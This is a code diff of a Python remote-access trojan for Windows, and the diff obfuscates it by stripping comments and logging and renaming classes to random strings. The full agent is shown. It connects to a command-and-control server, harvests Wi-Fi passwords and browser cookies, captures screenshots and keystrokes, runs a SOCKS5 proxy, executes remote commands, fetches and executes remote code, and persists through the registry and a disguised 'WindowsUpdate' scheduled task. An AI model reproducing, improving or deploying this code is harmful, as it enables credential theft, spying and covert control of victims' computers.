@@ -4,17 +4,13 @@ import platform
 from datetime import datetime, timedelta
 
 def install_module(module_name, pip_name=None):
-    """Helper function to install missing modules"""
     pip_name = pip_name or module_name
     try:
         subprocess.check_call([sys.executable, "-m", "pip", "install", pip_name])
-        print(f"Successfully installed {module_name}")
         return True
     except subprocess.CalledProcessError:
-        print(f"Failed to install {module_name}")
         return False
 
-# List of required modules with their pip names if different
 required_modules = [
     ('urllib3', None),
     ('Crypto', 'pycryptodome'),
@@ -27,7 +23,6 @@ required_modules = [
     ('mss', None)
 ]
 
-# Check and install missing modules
 for module, pip_name in required_modules:
     try:
         if module == 'wintypes':
@@ -45,13 +40,11 @@ for module, pip_name in required_modules:
         else:
             __import__(module.split('.')[0])
     except ImportError:
-        print(f"Module {module} not found. Attempting to install...")
         if pip_name:
             install_module(module, pip_name)
         else:
             install_module(module)
 
-# Now proceed with the imports
 try:
     import urllib3
     urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
@@ -88,15 +81,11 @@ try:
     import multiprocessing
   
     
-    print("All modules imported successfully!")
 except ImportError as e:
-    print(f"Failed to import module: {e}")
+    pass
     
 
 
-# ======================
-# Configuration
-# ======================
 class Config:
     def __init__(self):
         self.C2_SERVER = "https://namsos.kornrnune.no/8b7c6"
@@ -113,9 +102,6 @@ class Config:
         self.KILLDATE = "" if False else ""
 
 
-# ======================
-# Encryption
-# ======================
 class Crypto:
     def __init__(self, key, iv):
         if len(key) not in {16, 24, 32}:
@@ -137,10 +123,7 @@ class Crypto:
         pt = cipher.decrypt(ct)
         return json.loads(unpad(pt, AES.block_size))
 
-# ======================
-# Credential Harvester
-# ======================
-class CredentialHarvester:
+class BwYMYiWf:
     @staticmethod
     def get_wifi_passwords():
         try:
@@ -166,10 +149,7 @@ class CredentialHarvester:
         except:
             return []
 
-# ======================
-# Cookie Stealer
-# ======================
-class CookieStealer:
+class WJxflnlN:
     def __init__(self, logger=None):
         self.logger = logger or self._create_default_logger()
         self.chrome_debug_port = 9222
@@ -177,7 +157,6 @@ class CookieStealer:
         self.timeout = 10
         self.unique_domains = set()
         
-        # Browser configurations
         self.CHROME_PATH = rf"C:\Program Files\Google\Chrome\Application\chrome.exe"
         self.CHROME_USER_DATA_DIR = rf'{os.getenv("LOCALAPPDATA")}\Google\Chrome\User Data'
         self.CHROME_COOKIE_FILE = os.path.join(os.getenv('TEMP'), 'chrome_cookies.json')
@@ -193,10 +172,8 @@ class CookieStealer:
         self.FIREFOX_COOKIE_FILE = os.path.join(os.getenv('TEMP'), 'firefox_cookies.json')
 
     def steal_cookies(self):
-        """Main method to steal cookies from all browsers"""
         results = []
         
-        # Chrome
         chrome_data = self._process_browser_cookies(
             'chrome',
             self.CHROME_PATH,
@@ -206,7 +183,6 @@ class CookieStealer:
         if chrome_data:
             results.append(chrome_data)
         
-        # Edge
         edge_data = self._process_browser_cookies(
             'edge',
             self.EDGE_PATH,
@@ -216,7 +192,6 @@ class CookieStealer:
         if edge_data:
             results.append(edge_data)
         
-        # Firefox
         firefox_data = self._process_firefox_cookies()
         if firefox_data:
             results.append(firefox_data)
@@ -224,70 +199,57 @@ class CookieStealer:
         return results
 
     def _process_browser_cookies(self, browser_name, browser_path, port, user_data_dir):
-        """Process Chrome/Edge cookies"""
         try:
-            self._log('info', f"Processing {browser_name} cookies")
+            pass
             
-            # Start browser in debug mode
             proc = self._start_browser_debug(browser_path, port, user_data_dir)
             if not proc:
                 return None
 
-            # Wait for browser to start
             time.sleep(5)
             
-            # Get cookies via debug protocol
             cookies = self._get_cookies_via_debug(port)
             
-            # Clean up browser process
             proc.terminate()
             proc.wait()
 
             if not cookies:
                 return None
 
-            # Transform cookies to standard format
             transformed = self._transform_cookies(cookies)
             
-            # Package cookies for transmission
             return self._package_cookies(transformed, browser_name)
 
         except Exception as e:
-            self._log('error', f"{browser_name} cookie processing failed: {str(e)}")
+            pass
             return None
 
     def _process_firefox_cookies(self):
-        """Process Firefox cookies"""
         try:
-            self._log('info', "Processing Firefox cookies")
+            pass
             
-            # Find Firefox profile
             profile_dir = self._find_firefox_profile()
             if not profile_dir:
                 return None
 
-            # Extract cookies from SQLite database
             cookies = self._extract_firefox_cookies(profile_dir)
             if not cookies:
                 return None
 
-            # Transform to standard format
             transformed = self._transform_cookies(cookies)
             
-            # Package for transmission
             return self._package_cookies(transformed, 'firefox')
 
         except Exception as e:
-            self._log('error', f"Firefox cookie processing failed: {str(e)}")
+            pass
             return None
 
     def _transform_cookies(self, cookies):
-        """Transform cookies into standard format with corrected sameSite values"""
         transformed = []
         for cookie in cookies:
-            if len(cookie) == 8:  # Firefox cookies
+            if len(cookie) == 8:
                 name, value, domain, path, expiry, is_secure, is_http_only, same_site = cookie
-            else:  # Chrome/Edge cookies
+            else:
                 name = cookie['name']
                 value = cookie['value']
                 domain = cookie['domain']
@@ -297,7 +259,6 @@ class CookieStealer:
                 is_http_only = cookie.get('httpOnly', False)
                 same_site = cookie.get('sameSite', 'unspecified')
             
-            # Fix sameSite values to match allowed options
             if same_site.lower() == 'none':
                 same_site = 'no_restriction'
             elif same_site.lower() == 'lax':
@@ -305,7 +266,7 @@ class CookieStealer:
             elif same_site.lower() == 'strict':
                 same_site = 'strict'
             else:
-                same_site = 'unspecified'  # default if not matching any known value
+                same_site = 'unspecified'
             
             transformed_cookie = {
                 "domain": domain,
@@ -324,12 +285,10 @@ class CookieStealer:
         return transformed
 
     def _create_junctions(self):
-        """Create junctions for Chrome and Edge user data directories"""
         temp_dir = os.getenv('TEMP')
         chrome_junction = os.path.join(temp_dir, 'g')
         edge_junction = os.path.join(temp_dir, 'e')
 
-        # Remove existing junctions if they exist
         for junction in [chrome_junction, edge_junction]:
             if os.path.exists(junction):
                 try:
@@ -338,29 +297,26 @@ class CookieStealer:
                     else:
                         os.remove(junction)
                 except Exception as e:
-                    self._log('error', f"Failed to remove existing junction {junction}: {str(e)}")
+                    pass
 
-        # Create junctions using mklink /j
         try:
             subprocess.check_call(f'mklink /j "{chrome_junction}" "{self.CHROME_USER_DATA_DIR}"', shell=True)
-            self._log('info', f"Created junction {chrome_junction} -> {self.CHROME_USER_DATA_DIR}")
+            pass
         except Exception as e:
-            self._log('error', f"Failed to create junction for Chrome: {str(e)}")
+            pass
 
         try:
             subprocess.check_call(f'mklink /j "{edge_junction}" "{self.EDGE_USER_DATA_DIR}"', shell=True)
-            self._log('info', f"Created junction {edge_junction} -> {self.EDGE_USER_DATA_DIR}")
+            pass
         except Exception as e:
-            self._log('error', f"Failed to create junction for Edge: {str(e)}")
+            pass
 
         return chrome_junction, edge_junction
 
     def _start_browser_debug(self, browser_path, port, user_data_dir):
-        """Start browser in debug mode"""
         try:
             self._kill_browser(os.path.basename(browser_path))
 
-            # Create junctions and use them if user_data_dir matches Chrome or Edge paths
             chrome_junction, edge_junction = self._create_junctions()
             if user_data_dir == self.CHROME_USER_DATA_DIR:
                 user_data_dir = chrome_junction
@@ -380,11 +336,10 @@ class CookieStealer:
                                   stdout=subprocess.DEVNULL,
                                   stderr=subprocess.DEVNULL)
         except Exception as e:
-            self._log('error', f"Failed to start browser: {str(e)}")
+            pass
             return None
 
     def _kill_browser(self, process_name):
-        """Kill browser process if running"""
         try:
             subprocess.run(f'taskkill /F /IM {process_name}', shell=True,
                          stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
@@ -393,7 +348,6 @@ class CookieStealer:
 
     def _get_cookies_via_debug(self, port):
         import websocket 
-        """Get cookies using Chrome DevTools Protocol"""
         try:
             debug_url = f'http://localhost:{port}/json'
             response = requests.get(debug_url, timeout=self.timeout)
@@ -414,21 +368,18 @@ class CookieStealer:
             response = json.loads(ws.recv())
             return response['result']['cookies']
         except Exception as e:
-            self._log('error', f"Debug protocol error: {str(e)}")
+            pass
             return []
         finally:
             if 'ws' in locals():
                 ws.close()
 
     def _find_firefox_profile(self):
-        """Find Firefox profile directory, checking multiple possible locations"""
         try:
             all_profiles = []
 
-            # Check all possible Firefox profile directories
             for profile_dir in self.FIREFOX_PROFILE_DIRS:
                 try:
-                    # Handle wildcard in path for Microsoft Store Firefox
                     if '*' in profile_dir:
                         import glob
                         matching_dirs = glob.glob(profile_dir)
@@ -445,33 +396,29 @@ class CookieStealer:
                                 if os.path.isdir(profile_path):
                                     all_profiles.append(profile_path)
                 except Exception as e:
-                    self._log('error', f"Error checking profile directory {profile_dir}: {str(e)}")
+                    pass
                     continue
 
             if not all_profiles:
                 return None
 
-            # First, try to find profiles with cookies.sqlite (indicating active profiles)
             for profile in all_profiles:
                 cookies_db = os.path.join(profile, 'cookies.sqlite')
                 if os.path.exists(cookies_db):
-                    self._log('info', f"Found Firefox profile with cookies: {profile}")
+                    pass
                     return profile
 
-            # If no profile has cookies.sqlite, return the most recently modified profile
-            # (Firefox may create profiles that haven't been used yet)
             if all_profiles:
                 most_recent = max(all_profiles, key=os.path.getmtime)
-                self._log('info', f"Using most recent Firefox profile: {most_recent}")
+                pass
                 return most_recent
 
             return None
         except Exception as e:
-            self._log('error', f"Failed to find Firefox profile: {str(e)}")
+            pass
             return None
 
     def _extract_firefox_cookies(self, profile_dir):
-        """Extract cookies from Firefox SQLite database"""
         try:
             cookies_db = os.path.join(profile_dir, 'cookies.sqlite')
             if not os.path.exists(cookies_db):
@@ -480,7 +427,6 @@ class CookieStealer:
             conn = sqlite3.connect(cookies_db)
             cursor = conn.cursor()
             
-            # Modified query to ensure all fields are properly handled
             cursor.execute("""
                 SELECT 
                     CAST(name AS TEXT) as name,
@@ -497,29 +443,27 @@ class CookieStealer:
             cookies = []
             for row in cursor.fetchall():
                 try:
-                    # Ensure all values are properly converted
                     cookies.append((
-                        str(row[0]),  # name
-                        str(row[1]),  # value
-                        str(row[2]),  # host
-                        str(row[3]),  # path
-                        int(row[4]) if row[4] else 0,  # expiry
-                        bool(row[5]),  # isSecure
-                        bool(row[6]),  # isHttpOnly
-                        str(row[7]) if row[7] else 'none'  # sameSite
+                        str(row[0]),
+                        str(row[1]),
+                        str(row[2]),
+                        str(row[3]),
+                        int(row[4]) if row[4] else 0,
+                        bool(row[5]),
+                        bool(row[6]),
+                        str(row[7]) if row[7] else 'none'
                     ))
                 except Exception as e:
-                    self._log('error', f"Error processing Firefox cookie: {str(e)}")
+                    pass
                     continue
             
             conn.close()
             return cookies
         except Exception as e:
-            self._log('error', f"Failed to extract Firefox cookies: {str(e)}")
+            pass
             return []
 
     def _get_system_info(self):
-        """Get system information."""
         try:
             ip_info = requests.get('https://ipinfo.io', timeout=5).json()
             return {
@@ -541,7 +485,6 @@ class CookieStealer:
             }
 
     def _extract_unique_domains(self, cookies):
-        """Extract unique domains from cookies."""
         unique_domains = set()
         for cookie in cookies:
             domain = cookie.get('domain', '')
@@ -550,19 +493,15 @@ class CookieStealer:
         return list(unique_domains)
 
     def _package_cookies(self, cookies, browser_name):
-        """Package cookies into base64 encoded JSON with system info"""
         try:
             if not cookies:
                 return None
                 
-            # Extract unique domains
             unique_domains = self._extract_unique_domains(cookies)
             self.unique_domains.update(unique_domains)
             
-            # Get system info
             system_info = self._get_system_info()
             
-            # Create temporary file
             temp_dir = os.path.join(os.getenv('TEMP'), 'cookie_stealer')
             os.makedirs(temp_dir, exist_ok=True)
             
@@ -570,11 +509,9 @@ class CookieStealer:
             with open(temp_file, 'w') as f:
                 json.dump(cookies, f, indent=4)
             
-            # Read file content
             with open(temp_file, 'rb') as f:
                 cookie_data = f.read()
             
-            # Clean up
             os.remove(temp_file)
             
             return {
@@ -587,7 +524,7 @@ class CookieStealer:
                 }
             }
         except Exception as e:
-            self._log('error', f"Failed to package {browser_name} cookies: {str(e)}")
+            pass
             return None
 
     def _create_default_logger(self):
@@ -603,68 +540,60 @@ class CookieStealer:
         if self.logger:
             getattr(self.logger, level)(message)
 
-# ======================
-# System Functions
-# ======================
 class SystemUtils:
     @staticmethod
     def take_screenshot():
         logger = logging.getLogger('SystemUtils')
         try:
-            logger.debug("Attempting to take screenshot")
+            pass
 
-            # Try pyautogui first
             try:
-                logger.debug("Capturing screen with pyautogui")
+                pass
                 screenshot = pyautogui.screenshot()
 
-                logger.debug("Converting screenshot to bytes buffer")
+                pass
                 buffered = io.BytesIO()
                 screenshot.save(buffered, format="PNG")
                 buffered.seek(0)
 
-                logger.debug("Encoding screenshot to base64")
+                pass
                 screenshot_data = base64.b64encode(buffered.read()).decode('utf-8')
 
-                logger.debug("Screenshot captured and encoded successfully")
+                pass
                 return screenshot_data
             except Exception as e:
-                logger.warning(f"PyAutoGUI screenshot failed: {str(e)}, trying MSS fallback")
+                pass
 
-                # Fallback to MSS - import here to avoid global scope issues
                 try:
                     import mss
                     import mss.tools
 
-                    logger.debug("Using MSS for screenshot capture")
+                    pass
                     with mss.mss() as sct:
-                        # Capture the entire virtual screen (all monitors)
-                        monitor = sct.monitors[0]  # Primary monitor
+                        monitor = sct.monitors[0]
                         screenshot = sct.grab(monitor)
 
-                        # Convert to PNG bytes
                         png_bytes = mss.tools.to_png(screenshot.rgb, screenshot.size)
 
-                        # Encode to base64
                         screenshot_data = base64.b64encode(png_bytes).decode('utf-8')
 
-                        logger.debug("Screenshot captured with MSS and encoded successfully")
+                        pass
                         return screenshot_data
                 except ImportError:
-                    logger.error("MSS not available for screenshot fallback")
+                    pass
                     return None
                 except Exception as mss_error:
-                    logger.error(f"MSS screenshot failed: {str(mss_error)}")
+                    pass
                     return None
 
         except ImportError as e:
-            logger.error(f"Required library not available: {str(e)}", exc_info=True)
+            pass
             return None
         except PermissionError as e:
-            logger.error(f"Permission denied when taking screenshot: {str(e)}", exc_info=True)
+            pass
             return None
         except Exception as e:
-            logger.error(f"Unexpected error during screenshot capture: {str(e)}", exc_info=True)
+            pass
             return None
     @staticmethod
     def get_system_info():
@@ -755,28 +684,23 @@ class SystemUtils:
         except Exception as e:
             return {"error": str(e)}
 
-# ======================
-# Persistence
-# ======================
 class Persistence:
     @staticmethod
     def _download_to_registry(url, value_name, c2_server):
         logger = logging.getLogger('agent.persistence.download')
         try:
-            logger.info(f"Attempting to download content from {url}")
+            pass
             response = requests.get(url, verify=False)
             response.raise_for_status()
-            logger.debug(f"Successfully downloaded {len(response.content)} bytes")
+            pass
             
-            # More reliable admin check
             is_admin = False
             try:
                 import ctypes
                 is_admin = ctypes.windll.shell32.IsUserAnAdmin() != 0
-                logger.debug(f"Admin privileges: {is_admin}")
+                pass
             except Exception as e:
-                logger.debug(f"Admin check failed: {str(e)}")
-                # Fallback method
+                pass
                 try:
                     test_key = winreg.OpenKey(
                         winreg.HKEY_LOCAL_MACHINE,
@@ -793,25 +717,24 @@ class Persistence:
                     else r"Software\Microsoft\Accessibility\Setup")
             root_key = winreg.HKEY_LOCAL_MACHINE if is_admin else winreg.HKEY_CURRENT_USER
             
-            logger.info(f"Storing {value_name} in registry at {root_key}\\{reg_path}")
+            pass
             
             try:
-                # Ensure we have write permissions by using correct access flags
                 access = winreg.KEY_WRITE | winreg.KEY_READ
                 key = winreg.CreateKeyEx(root_key, reg_path, 0, access)
                 winreg.SetValueEx(key, value_name, 0, winreg.REG_BINARY, response.content)
                 winreg.CloseKey(key)
-                logger.info(f"Successfully stored {value_name} in registry")
+                pass
                 return True
             except Exception as e:
-                logger.error(f"Failed to write to registry: {str(e)}")
+                pass
                 return False
                 
         except requests.RequestException as e:
-            logger.error(f"Download failed: {str(e)}")
+            pass
             return False
         except Exception as e:
-            logger.error(f"Unexpected error in _download_to_registry: {str(e)}", exc_info=True)
+            pass
             return False
 
     @staticmethod
@@ -870,7 +793,6 @@ class Persistence:
                 'echo     script = value.decode(\'utf-8\'^) if regtype == winreg.REG_BINARY else value',
                 'echo     exec(script^)',
                 'echo except Exception as e:',
-                'echo     print(f\'Error: {e}\'^)',
                 'echo     sys.exit(1^)',
                 ') > "%py_script%" 2>nul',
                 '',
@@ -887,21 +809,20 @@ class Persistence:
             batch_code = '\r\n'.join(batch_lines)
             return base64.b64encode(batch_code.encode('utf-8')).decode('utf-8')
         except Exception as e:
-            logger.error(f"Failed to generate batch runner: {str(e)}", exc_info=True)
+            pass
             raise
 
     @staticmethod
     def _create_scheduled_task():
         logger = logging.getLogger('agent.persistence.task')
         try:
-            # Check admin status
             is_admin = False
             try:
                 import ctypes
                 is_admin = ctypes.windll.shell32.IsUserAnAdmin() != 0
-                logger.debug(f"Admin privileges: {is_admin}")
+                pass
             except Exception as e:
-                logger.debug(f"Admin check failed: {str(e)}")
+                pass
                 try:
                     test_key = winreg.OpenKey(
                         winreg.HKEY_LOCAL_MACHINE,
@@ -915,38 +836,34 @@ class Persistence:
                     is_admin = False
 
             task_name = "WindowsUpdate"
-            logger.debug(f"Generated task name: {task_name}")
+            pass
             
             encoded_batch = Persistence._generate_batch_runner()
-            logger.debug("Successfully generated encoded batch runner")
+            pass
             
-            # Create batch file in Public directory
             batch_path = os.path.join(os.getenv('PUBLIC'), "documents", "runner.cmd")
-            logger.debug(f"Writing batch runner to {batch_path}")
+            pass
             
             decoded_batch = base64.b64decode(encoded_batch).decode('utf-8')
             with open(batch_path, 'w') as f:
                 f.write(decoded_batch)
             
-            logger.info(f"Batch runner created at {batch_path}")
+            pass
 
-            # Different approach for non-admin users
             if not is_admin:
-                logger.info("Running as non-admin, using alternate persistence method")
+                pass
                 
-                # Create registry run key instead of scheduled task
                 try:
                     key_path = r"Software\Microsoft\Windows\CurrentVersion\Run"
                     key = winreg.OpenKey(winreg.HKEY_CURRENT_USER, key_path, 0, winreg.KEY_SET_VALUE)
                     winreg.SetValueEx(key, task_name, 0, winreg.REG_SZ, f'conhost --headless cmd /c "{batch_path}"')
                     winreg.CloseKey(key)
-                    logger.info(f"Created Run registry key for current user")
+                    pass
                     return task_name
                 except Exception as e:
-                    logger.error(f"Failed to create Run registry key: {str(e)}")
+                    pass
                     return None
 
-            # Admin task creation (original code)
             task_xml_lines = [
                 '<Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">',
                 '    <Triggers>',
@@ -973,12 +890,12 @@ class Persistence:
             ]
             
             xml_path = os.path.join(os.getenv('TEMP'), f'task_{random.randint(1000,9999)}.xml')
-            logger.debug(f"Writing task XML to {xml_path}")
+            pass
             
             with open(xml_path, 'w') as f:
                 f.write("\n".join(task_xml_lines))
             
-            logger.info(f"Creating scheduled task '{task_name}'")
+            pass
             result = subprocess.run(
                 ['schtasks', '/Create', '/TN', task_name, '/XML', xml_path, '/F'],
                 creationflags=subprocess.CREATE_NO_WINDOW,
@@ -987,51 +904,51 @@ class Persistence:
             )
             
             if result.returncode == 0:
-                logger.info(f"Successfully created task '{task_name}'")
+                pass
             else:
-                logger.error(f"Failed to create task. STDOUT: {result.stdout} STDERR: {result.stderr}")
+                pass
                 return None
             
             return task_name
         except Exception as e:
-            logger.error(f"Failed to create scheduled task: {str(e)}", exc_info=True)
+            pass
             return None
         finally:
             try:
                 if 'xml_path' in locals() and os.path.exists(xml_path):
                     os.remove(xml_path)
-                    logger.debug(f"Cleaned up temporary XML file: {xml_path}")
+                    pass
             except Exception as e:
-                logger.error(f"Failed to clean up XML file: {str(e)}")
+                pass
 
     @staticmethod
     def install(c2_server):
         logger = logging.getLogger('agent.persistence.install')
         try:
-            logger.info(f"Starting persistence installation with C2: {c2_server}")
+            pass
             
             if platform.system() != "Windows":
-                logger.error("Non-Windows platform detected")
+                pass
                 return {"status": "error", "message": "Only Windows supported"}
             
-            logger.info("Downloading and storing engine (Python package)")
+            pass
             if not Persistence._download_to_registry(f"{c2_server}//a/p", "engine", c2_server):
-                logger.error("Failed to store engine in registry")
+                pass
                 return {"status": "error", "message": "Failed to store engine in registry"}
             
-            logger.info("Downloading and storing lube (Python script)")
+            pass
             if not Persistence._download_to_registry(f"{c2_server}//a/d", "lube", c2_server):
-                logger.error("Failed to store lube in registry")
+                pass
                 return {"status": "error", "message": "Failed to store lube in registry"}
             
-            logger.info("Creating scheduled task")
+            pass
             task_name = Persistence._create_scheduled_task()
             if not task_name:
-                logger.error("Failed to create scheduled task")
+                pass
                 return {"status": "error", "message": "Failed to create scheduled task"}
             
             success_msg = "Persistence installed successfully"
-            logger.info(success_msg)
+            pass
             return {
                 "status": "success", 
                 "message": success_msg,
@@ -1042,15 +959,12 @@ class Persistence:
             }
             
         except Exception as e:
-            logger.error(f"Installation failed: {str(e)}", exc_info=True)
+            pass
             return {"status": "error", "message": str(e)}
         
 
 
 
-# ======================
-# SOCKS5 Proxy
-# ======================
 class SOCKS5Proxy:
     def __init__(self, port):
         self.port = port
@@ -1142,12 +1056,9 @@ class SOCKS5Proxy:
             except:
                 break
 
-# ======================
-# Keylogger
-# ======================
 import threading
 
-class Keylogger:
+class oPKBRbrF:
     def __init__(self):
         self.log = ""
         self.listener = None
@@ -1155,7 +1066,7 @@ class Keylogger:
         self.ws_client = None
         self.lock = threading.Lock()
         self.batch_size = 50
-        self.batch_interval = 5  # seconds
+        self.batch_interval = 5
         self._last_send_time = 0
         self.logger = logging.getLogger('keylogger')
         if not self.logger.hasHandlers():
@@ -1167,22 +1078,22 @@ class Keylogger:
 
     def start(self):
         if self.running.is_set():
-            self.logger.debug("Keylogger start called but already running")
+            pass
             return {"status": "error", "message": "Keylogger already running"}
         
-        self.logger.debug("Keylogger start called")
+        pass
         self.running.set()
         self.log = ""
         self._last_send_time = time.time()
         self.listener = keyboard.Listener(on_press=self._on_key_press)
         self.listener.start()
-        self.logger.debug("Keylogger started and listener started")
+        pass
         self._start_sending_thread()
         return {"status": "success", "message": "Keylogger started"}
 
     def _start_sending_thread(self):
         def send_loop():
-            self.logger.debug("Keylogger sending thread started")
+            pass
             while self.running.is_set():
                 time.sleep(self.batch_interval)
                 self._send_logs()
@@ -1190,9 +1101,9 @@ class Keylogger:
 
     def _on_key_press(self, key):
         if not self.running.is_set():
-            self.logger.debug("Keylogger received key press but not running, ignoring")
+            pass
             return
-        self.logger.debug(f"Key pressed: {key}")
+        pass
         try:
             char = str(key.char)
         except AttributeError:
@@ -1209,47 +1120,47 @@ class Keylogger:
 
     def _send_logs(self):
         if not self.ws_client or not self.running.is_set():
-            self.logger.debug("Keylogger _send_logs: ws_client missing or not running")
+            pass
             return
         with self.lock:
             if not self.log:
-                self.logger.debug("Keylogger _send_logs: no logs to send")
+                pass
                 return
             data_to_send = self.log
             self.log = ""
             self._last_send_time = time.time()
         try:
-            self.logger.debug(f"Keylogger _send_logs: sending {len(data_to_send)} chars")
+            pass
             if self.ws_client and self.ws_client.socket:
-                self.logger.debug(f"Emitting keylogger_data event with data: agent_id={self.ws_client.agent_id}, keys_length={len(data_to_send)}")
+                pass
                 self.ws_client.socket.emit('keylogger_data', {
                     'agent_id': self.ws_client.agent_id,
                     'keys': data_to_send,
                     'timestamp': datetime.now().strftime('%Y-%m-%d %H:%M:%S %Z')
                 }, namespace='/keylogger')
-                self.logger.debug("Keylogger _send_logs: sent successfully")
+                pass
             else:
-                self.logger.debug("Keylogger _send_logs: ws_client or socket not available")
+                pass
         except Exception as e:
-            self.logger.error(f"Failed to send keylogger data: {str(e)}")
+            pass
 
     def stop(self):
         if not self.running.is_set():
-            self.logger.debug("Keylogger stop called but not running")
+            pass
             return {"status": "error", "message": "Keylogger not running"}
         
-        self.logger.debug("Keylogger stop called")
+        pass
         self.running.clear()
         if self.listener:
             self.listener.stop()
-            self.logger.debug("Keylogger listener stopped")
+            pass
             self.listener.join()
-            self.logger.debug("Keylogger listener thread joined")
+            pass
             self.listener = None
         else:
-            self.logger.debug("Keylogger listener was None")
+            pass
         self._send_logs()
-        self.logger.debug("Keylogger stopped")
+        pass
         return {"status": "success", "message": "Keylogger stopped"}
 
     def get_logs(self):
@@ -1259,16 +1170,11 @@ class Keylogger:
         return logs
 
 
-# ======================
-# Shellcode-Runner
-# ======================
 if platform.system() == 'Windows':
     class ShellcodeRunner:
         @staticmethod
         def execute_runner(runner_url):
-            """Execute the runner script in one line and capture output"""
             try:
-                # Create the one-liner command
                 cmd = [
                     sys.executable,
                     "-c",
@@ -1276,7 +1182,6 @@ if platform.system() == 'Windows':
                     f"import requests;url='{runner_url}';exec(requests.get(url,verify=False).text)"
                 ]
                 
-                # Run synchronously and capture output
                 result = subprocess.run(
                     cmd,
                     stdout=subprocess.PIPE,
@@ -1301,9 +1206,6 @@ if platform.system() == 'Windows':
             
 
 
-# ======================
-# WebSocket Client
-# ======================
 class WebSocketClient:
     def __init__(self, agent_id, crypto, server_url, config, namespace):
         self.agent_id = agent_id
@@ -1315,7 +1217,7 @@ class WebSocketClient:
         self.connected = False
         self.current_dir = os.getcwd()
         self._setup_logger()
-        self._connection_timeout = 10  # seconds
+        self._connection_timeout = 10
 
     def _setup_logger(self):
         self.logger = logging.getLogger('websocket')
@@ -1326,17 +1228,14 @@ class WebSocketClient:
         self.logger.addHandler(handler)
 
     def _setup_event_handlers(self):
-        """Setup all WebSocket event handlers"""
         if self.namespace == '/terminal':
             @self.socket.on('execute_command', namespace='/terminal')
             def on_command(data):
                 try:
-                    self.logger.info(f"Executing command: {data.get('command')}")
+                    pass
                     
-                    # Execute the command and get results
                     result = self._execute_command(data.get('command', ''))
                     
-                    # Format the response properly
                     response = {
                         'agent_id': self.agent_id,
                         'command': data.get('command', ''),
@@ -1345,11 +1244,11 @@ class WebSocketClient:
                         'current_dir': result.get('current_dir', '')
                     }
                     
-                    self.logger.debug(f"Sending command result: {response}")
+                    pass
                     self.socket.emit('command_result', response, namespace='/terminal')
                     
                 except Exception as e:
-                    self.logger.error(f"Command handling failed: {str(e)}")
+                    pass
                     self.socket.emit('command_result', {
                         'agent_id': self.agent_id,
                         'error': f"Command processing error: {str(e)}",
@@ -1358,29 +1257,28 @@ class WebSocketClient:
             
             @self.socket.on('force_kill', namespace='/terminal')
             def on_force_kill(data):
-                self._log_info("[!] Received forced kill command")
+                pass
                 self._immediate_self_destruct()
 
     def connect(self):
         try:
-            self.logger.info(f"Connecting to WebSocket at {self.server_url} namespace {self.namespace}")
+            pass
             
             self.socket = socketio.Client(
                 ssl_verify=False,
                 reconnection=True,
-                reconnection_attempts=0,  # Unlimited reconnection attempts
+                reconnection_attempts=0,
                 reconnection_delay=3000,
                 logger=True,
                 engineio_logger=True
             )
 
-            # Add connection verification timeout
-            connection_timeout = 10  # seconds
+            connection_timeout = 10
             connected_event = threading.Event()
 
             @self.socket.on('connect', namespace=self.namespace)
             def on_connect():
-                self.logger.info(f"WebSocket connected on {self.namespace}, authenticating...")
+                pass
                 try:
                     auth_data = {
                         'agent_id': self.agent_id,
@@ -1394,25 +1292,23 @@ class WebSocketClient:
                     self.connected = True
                     connected_event.set()
                 except Exception as e:
-                    self.logger.error(f"Authentication failed: {str(e)}")
+                    pass
 
             @self.socket.on('disconnect', namespace=self.namespace)
             def on_disconnect():
-                self.logger.warning(f"WebSocket disconnected from {self.namespace}")
+                pass
                 self.connected = False
 
-            # Start keep-alive ping thread
             def keep_alive_loop():
                 while self.connected:
                     try:
                         self.socket.emit('keep_alive', {'agent_id': self.agent_id}, namespace=self.namespace)
-                        self.logger.debug("Sent keep_alive ping")
+                        pass
                     except Exception as e:
-                        self.logger.error(f"Failed to send keep_alive ping: {str(e)}")
+                        pass
                     time.sleep(25)
             threading.Thread(target=keep_alive_loop, daemon=True).start()
 
-            # Connect with timeout
             self.socket.connect(
                 self.server_url,
                 headers={
@@ -1424,23 +1320,22 @@ class WebSocketClient:
             )
 
             if not connected_event.wait(connection_timeout):
-                self.logger.error("WebSocket connection timed out")
+                pass
                 return False
             
-            self.logger.info("WebSocket connection established successfully")
+            pass
             return True
 
         except Exception as e:
-            self.logger.error(f"WebSocket connection failed: {str(e)}")
+            pass
             return False
     
    
         
     def _execute_command(self, command):
         try:
-            self.logger.info(f"Executing: {command}")
+            pass
             
-            # Handle CD command separately
             if command.lower().startswith('cd '):
                 new_dir = command[3:].strip()
                 try:
@@ -1457,7 +1352,6 @@ class WebSocketClient:
                         'current_dir': self.current_dir
                     }
 
-            # Execute regular commands
             result = subprocess.run(
                 command,
                 shell=True,
@@ -1490,16 +1384,13 @@ class WebSocketClient:
     def disconnect(self):
         if self.socket:
             try:
-                self.logger.info("Disconnecting WebSocket")
+                pass
                 self.socket.disconnect()
                 self.socket = None
             except Exception as e:
-                self.logger.error(f"Disconnect error: {str(e)}")
+                pass
         self.connected = False
 
-# ======================
-# Main Agent Class
-# ======================
 class Agent:
     def __init__(self):
         self.config = Config()
@@ -1507,7 +1398,7 @@ class Agent:
         self.agent_id = self._generate_agent_id()
         self._setup_logger()
         self.socks_proxy = SOCKS5Proxy(self.config.SOCKS5_PORT)
-        self.keylogger = Keylogger()
+        self.keylogger = oPKBRbrF()
         self.ws_client = None
         self.last_checkin = 0
         self.jitter = 0.3
@@ -1525,19 +1416,19 @@ class Agent:
 
     def _log(self, level, message):
         if level == 'debug':
-            self.logger.debug(message)
+            pass
         elif level == 'info':
-            self.logger.info(message)
+            pass
         elif level == 'warning':
-            self.logger.warning(message)
+            pass
         elif level == 'error':
-            self.logger.error(message)
+            pass
 
     def _log_error(self, message):
-        self.logger.error(message)
+        pass
 
     def _log_info(self, message):
-        self.logger.info(message)
+        pass
 
     def _generate_agent_id(self):
         return f"{platform.node()}-{os.getlogin()}-{hash(os.getcwd())}"
@@ -1558,7 +1449,7 @@ class Agent:
         if not self._initial_checkin or (time.time() - self._initial_checkin) > 86400:
             data["credentials"] = {
                 
-                "wifi": CredentialHarvester.get_wifi_passwords()
+                "wifi": BwYMYiWf.get_wifi_passwords()
             }
             if not self._initial_checkin:
                 self._initial_checkin = time.time()
@@ -1574,18 +1465,13 @@ class Agent:
         return data
     
     def _immediate_self_destruct(self):
-        """Force immediate termination with server notification"""
         try:
-            # 1. Disconnect all active connections
             self.stop()
             
